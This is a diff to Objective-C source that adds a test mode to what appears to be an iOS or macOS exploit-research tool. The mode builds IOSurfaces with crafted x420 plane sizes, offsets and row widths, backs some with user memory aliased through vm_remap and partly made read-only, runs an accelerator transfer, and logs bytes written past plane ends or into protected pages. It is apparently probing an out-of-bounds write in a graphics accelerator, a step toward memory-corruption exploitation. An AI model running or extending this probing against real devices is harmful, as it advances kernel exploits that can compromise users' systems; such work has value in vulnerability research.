@@ -297,6 +297,11 @@
                 _title = @"Iso 3e-43: x420 Abort/Bounds";
                 _subtitle = @"x420 65600/69632/73728(b2w) abort threshold, h4, rev-planes, p0-tail prot";
                 break;
+            case KPRebootIsolationModeAutoX420_WidthCutoffAndWriteCap:
+                _identifier = @"v5.iso.autox420_wcutoff";
+                _title = @"Iso 3e-44: x420 WidthCutoff/Cap";
+                _subtitle = @"x420 65664/66560/67584 abort threshold, 65600(b2w) row cap, RO-tail, same-off";
+                break;
         }
     }
     return self;
@@ -4421,6 +4426,155 @@
                 }
                 if (aliasPtr) vm_deallocate(mach_task_self(), aliasPtr, abCases[ci].allocSz);
                 if (uPtr) vm_deallocate(mach_task_self(), uPtr, abCases[ci].allocSz);
+            }
+            if (src16384x16) CFRelease(src16384x16);
+            if (src4096x16) CFRelease(src4096x16);
+            if (src1024x16) CFRelease(src1024x16);
+        } else if (self.mode == KPRebootIsolationModeAutoX420_WidthCutoffAndWriteCap) {
+            IOSurfaceRef (^makeBgraSrc)(NSInteger, NSInteger) = ^IOSurfaceRef(NSInteger w, NSInteger h) {
+                NSDictionary *props = @{
+                    (__bridge NSString *)kIOSurfaceWidth: @(w),
+                    (__bridge NSString *)kIOSurfaceHeight: @(h),
+                    (__bridge NSString *)kIOSurfaceBytesPerElement: @4,
+                    (__bridge NSString *)kIOSurfacePixelFormat: @((uint32_t)'BGRA')
+                };
+                IOSurfaceRef s = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+                if (s && IOSurfaceLock(s, 0, NULL) == KERN_SUCCESS) {
+                    void *sb = IOSurfaceGetBaseAddress(s);
+                    size_t sSz = IOSurfaceGetAllocSize(s);
+                    if (sb && sSz > 0) memset(sb, 0x5a, sSz);
+                    IOSurfaceUnlock(s, 0, NULL);
+                }
+                return s;
+            };
+            IOSurfaceRef src1024x16 = makeBgraSrc(1024, 16);
+            IOSurfaceRef src4096x16 = makeBgraSrc(4096, 16);
+            IOSurfaceRef src16384x16 = makeBgraSrc(16384, 16);
+            struct KPWidthCutoffCase {
+                const char *tag;
+                int srcKind; // 0=1024x16, 1=4096x16, 2=16384x16
+                NSInteger width;
+                NSInteger height;
+                size_t bpr;
+                size_t p0Off;
+                size_t p0Sz;
+                size_t p1Off;
+                size_t p1Sz;
+                size_t allocSz;
+                BOOL useAliasProt;
+                vm_prot_t aliasProt;
+                size_t protOff;
+                size_t protLen;
+            };
+            static const struct KPWidthCutoffCase wcCases[6] = {
+                { "s16384_w65664_h16",    2, 65664, 16,  65664, 0, 1050624, 2162688,  525312, 3145728, NO,  VM_PROT_NONE,      0,     0 },
+                { "s16384_w66560_h16",    2, 66560, 16,  66560, 0, 1064960, 2195456,  532480, 3276800, NO,  VM_PROT_NONE,      0,     0 },
+                { "s16384_w67584_h16",    2, 67584, 16,  67584, 0, 1081344, 2228224,  540672, 3407872, NO,  VM_PROT_NONE,      0,     0 },
+                { "s16384_w65600_b2w",    2, 65600, 16, 131200, 0, 2099200, 2099200, 1049600, 3162112, NO,  VM_PROT_NONE,      0,     0 },
+                { "s1024_w8192_sameoff",  0,  8192, 16,   8192, 0,  131072,       0,   65536,  262144, NO,  VM_PROT_NONE,      0,     0 },
+                { "u4096_w32768_ro_tail", 1, 32768, 16,  32768, 0,  524288,  589824,  262144,  917504, YES, VM_PROT_READ, 851968, 32768 }
+            };
+            for (size_t ci = 0; ci < sizeof(wcCases) / sizeof(wcCases[0]); ci++) {
+                [KPLog.shared setBreadcrumb:[NSString stringWithFormat:@"iosa:%s", wcCases[ci].tag]];
+                IOSurfaceRef curSrc = nil;
+                if (wcCases[ci].srcKind == 2) curSrc = src16384x16;
+                else if (wcCases[ci].srcKind == 1) curSrc = src4096x16;
+                else curSrc = src1024x16;
+                if (!curSrc) {
+                    NSString *skipLine = [NSString stringWithFormat:@"  iosa:%s -> nil_src", wcCases[ci].tag];
+                    [KPLog.shared append:skipLine];
+                    [report appendFormat:@"%@\n", skipLine];
+                    continue;
+                }
+                vm_address_t uPtr = 0, aliasPtr = 0;
+                kern_return_t rmKr = (kern_return_t)0xe00002c7, protKr = (kern_return_t)0xe00002c7;
+                if (wcCases[ci].useAliasProt) {
+                    if (vm_allocate(mach_task_self(), &uPtr, wcCases[ci].allocSz, VM_FLAGS_ANYWHERE) != KERN_SUCCESS) {
+                        uPtr = 0;
+                    } else {
+                        memset((void *)uPtr, 0x11, wcCases[ci].allocSz);
+                        vm_prot_t curP = 0, maxP = 0;
+                        rmKr = vm_remap(mach_task_self(), &aliasPtr, wcCases[ci].allocSz, 0,
+                                        VM_FLAGS_ANYWHERE | VM_FLAGS_RETURN_DATA_ADDR,
+                                        mach_task_self(), uPtr, FALSE, &curP, &maxP, VM_INHERIT_SHARE);
+                    }
+                }
+                NSMutableDictionary *wcProps = [@{
+                    (__bridge NSString *)kIOSurfaceWidth: @(wcCases[ci].width),
+                    (__bridge NSString *)kIOSurfaceHeight: @(wcCases[ci].height),
+                    (__bridge NSString *)kIOSurfacePixelFormat: @((uint32_t)'x420'),
+                    (__bridge NSString *)kIOSurfaceAllocSize: @(wcCases[ci].allocSz),
+                    (__bridge NSString *)kIOSurfacePlaneInfo: @[
+                        @{ (__bridge NSString *)kIOSurfacePlaneWidth: @(wcCases[ci].width), (__bridge NSString *)kIOSurfacePlaneHeight: @(wcCases[ci].height), (__bridge NSString *)kIOSurfacePlaneBytesPerRow: @(wcCases[ci].bpr), (__bridge NSString *)kIOSurfacePlaneOffset: @(wcCases[ci].p0Off), (__bridge NSString *)kIOSurfacePlaneSize: @(wcCases[ci].p0Sz) },
+                        @{ (__bridge NSString *)kIOSurfacePlaneWidth: @(wcCases[ci].width / 2), (__bridge NSString *)kIOSurfacePlaneHeight: @(wcCases[ci].height / 2), (__bridge NSString *)kIOSurfacePlaneBytesPerRow: @(wcCases[ci].bpr), (__bridge NSString *)kIOSurfacePlaneOffset: @(wcCases[ci].p1Off), (__bridge NSString *)kIOSurfacePlaneSize: @(wcCases[ci].p1Sz) }
+                    ]
+                } mutableCopy];
+                if (uPtr) {
+                    wcProps[@"IOSurfaceAddress"] = @((uint64_t)uPtr);
+                }
+                IOSurfaceRef wcSurf = IOSurfaceCreate((__bridge CFDictionaryRef)wcProps);
+                if (wcSurf) {
+                    size_t wcSz = IOSurfaceGetAllocSize(wcSurf);
+                    size_t wcPl = IOSurfaceGetPlaneCount(wcSurf);
+                    if (!uPtr && IOSurfaceLock(wcSurf, 0, NULL) == KERN_SUCCESS) {
+                        void *wb = IOSurfaceGetBaseAddress(wcSurf);
+                        if (wb && wcSz > 0) memset(wb, 0x11, wcSz);
+                        IOSurfaceUnlock(wcSurf, 0, NULL);
+                    }
+                    if (wcCases[ci].useAliasProt && uPtr && wcCases[ci].protOff + wcCases[ci].protLen <= wcCases[ci].allocSz) {
+                        protKr = vm_protect(mach_task_self(), uPtr + wcCases[ci].protOff, wcCases[ci].protLen, FALSE, wcCases[ci].aliasProt);
+                    }
+                    kern_return_t wcKr = (kern_return_t)0xe00002c7;
+                    @try {
+                        wcKr = fTransfer(accel, curSrc, wcSurf, NULL, NULL, NULL, NULL);
+                    } @catch (NSException *ex) { (void)ex; wcKr = (kern_return_t)0xe00002bc; }
+                    NSArray<NSString *> *runs = @[];
+                    NSMutableString *p0Tail = [NSMutableString string];
+                    NSMutableString *p1Tail = [NSMutableString string];
+                    size_t ovrNon11 = 0;
+                    if (wcCases[ci].useAliasProt) {
+                        if (aliasPtr && rmKr == KERN_SUCCESS) {
+                            const uint8_t *ab = (const uint8_t *)aliasPtr;
+                            runs = [self modifiedRunsInBuffer:ab length:wcCases[ci].allocSz];
+                            size_t p0End = wcCases[ci].p0Off + wcCases[ci].p0Sz;
+                            for (size_t ti = p0End; ti < p0End + 16 && ti < wcCases[ci].allocSz; ti++) [p0Tail appendFormat:@"%02x", ab[ti]];
+                            size_t p1End = wcCases[ci].p1Off + wcCases[ci].p1Sz;
+                            for (size_t ti = p1End; ti < p1End + 16 && ti < wcCases[ci].allocSz; ti++) [p1Tail appendFormat:@"%02x", ab[ti]];
+                            for (size_t ti = wcCases[ci].protOff; ti < wcCases[ci].protOff + wcCases[ci].protLen && ti < wcCases[ci].allocSz; ti++) {
+                                if (ab[ti] != 0x11) ovrNon11++;
+                            }
+                        }
+                    } else if (IOSurfaceLock(wcSurf, kIOSurfaceLockReadOnly, NULL) == KERN_SUCCESS) {
+                        const uint8_t *wb = (const uint8_t *)IOSurfaceGetBaseAddress(wcSurf);
+                        if (wb && wcSz > 0) {
+                            runs = [self modifiedRunsInBuffer:wb length:wcSz];
+                            size_t p0End = wcCases[ci].p0Off + wcCases[ci].p0Sz;
+                            for (size_t ti = p0End; ti < p0End + 16 && ti < wcSz; ti++) [p0Tail appendFormat:@"%02x", wb[ti]];
+                            size_t p1End = wcCases[ci].p1Off + wcCases[ci].p1Sz;
+                            for (size_t ti = p1End; ti < p1End + 16 && ti < wcSz; ti++) [p1Tail appendFormat:@"%02x", wb[ti]];
+                        }
+                        IOSurfaceUnlock(wcSurf, kIOSurfaceLockReadOnly, NULL);
+                    }
+                    NSString *wcLine = wcCases[ci].useAliasProt
+                        ? [NSString stringWithFormat:@"  iosa:%s sz=%zu pl=%zu kr=0x%x rm=0x%x prot=0x%x ovrPg=%zu runs=[%@] p0Tail=%@ p1Tail=%@",
+                           wcCases[ci].tag, wcSz, wcPl, (unsigned)wcKr, (unsigned)rmKr, (unsigned)protKr, ovrNon11,
+                           [runs componentsJoinedByString:@","], p0Tail, p1Tail]
+                        : [NSString stringWithFormat:@"  iosa:%s sz=%zu pl=%zu kr=0x%x runs=[%@] p0Tail=%@ p1Tail=%@",
+                           wcCases[ci].tag, wcSz, wcPl, (unsigned)wcKr,
+                           [runs componentsJoinedByString:@","], p0Tail, p1Tail];
+                    [KPLog.shared append:wcLine];
+                    [report appendFormat:@"%@\n", wcLine];
+                    CFRelease(wcSurf);
+                } else {
+                    NSString *nilLine = [NSString stringWithFormat:@"  iosa:%s -> nil", wcCases[ci].tag];
+                    [KPLog.shared append:nilLine];
+                    [report appendFormat:@"%@\n", nilLine];
+                }
+                if (wcCases[ci].useAliasProt && uPtr && protKr == KERN_SUCCESS) {
+                    vm_protect(mach_task_self(), uPtr + wcCases[ci].protOff, wcCases[ci].protLen, FALSE, VM_PROT_READ | VM_PROT_WRITE);
+                }
+                if (aliasPtr) vm_deallocate(mach_task_self(), aliasPtr, wcCases[ci].allocSz);
+                if (uPtr) vm_deallocate(mach_task_self(), uPtr, wcCases[ci].allocSz);
             }
             if (src16384x16) CFRelease(src16384x16);
             if (src4096x16) CFRelease(src4096x16);
